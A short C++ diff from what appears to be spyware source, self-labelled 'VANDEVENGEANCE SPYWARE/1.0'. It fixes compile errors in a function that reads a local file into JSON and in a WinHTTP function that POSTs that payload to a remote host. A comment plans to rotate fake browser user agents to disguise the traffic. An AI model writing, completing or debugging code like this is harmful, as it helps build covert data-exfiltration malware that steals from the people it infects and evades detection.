@@ -3,12 +3,10 @@
 using json = nlohmann::json;
 
 std::string txt2json(wchar_t* txtPath) {
-    json j;
-
     std::ifstream inpFile(txtPath);
     if (!inpFile.is_open()) {
         std::cerr << "Failed to open file" << std::endl;
-        return;
+        return "";
     }
 
     try {
@@ -17,9 +15,10 @@ std::string txt2json(wchar_t* txtPath) {
     } catch (const json::parse_error& e) {
         std::cerr << "JSON parse error: " << e.what() << std::endl;
     }
+    return "";
 }
 
-bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstring& endpoint, const std::string& jsonPayload, bool useHttps = true) {
+bool SendJsonPost(const std::wstring& host, INTERNET_PORT port, const std::wstring& endpoint, const std::string& jsonPayload, bool useHttps) {
     // Add multiple fake user agents to randomly choose from: Mozilla/5.0 ...
     HINTERNET hSession = WinHttpOpen(
         L"VANDEVENGEANCE SPYWARE/1.0",
